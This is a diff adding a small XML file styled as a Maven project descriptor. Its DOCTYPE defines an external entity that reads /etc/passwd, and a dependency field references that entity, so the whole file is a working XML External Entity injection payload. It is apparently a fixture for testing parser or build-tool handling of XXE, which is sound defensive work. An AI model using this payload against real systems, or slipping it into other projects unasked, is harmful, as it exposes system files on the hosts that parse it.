@@ -1,0 +1,7 @@
+<?xml version="1.0"?>
+<!DOCTYPE project [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<project>
+  <dependencies>
+    <dependency><groupId>&xxe;</groupId><artifactId>a</artifactId></dependency>
+  </dependencies>
+</project>
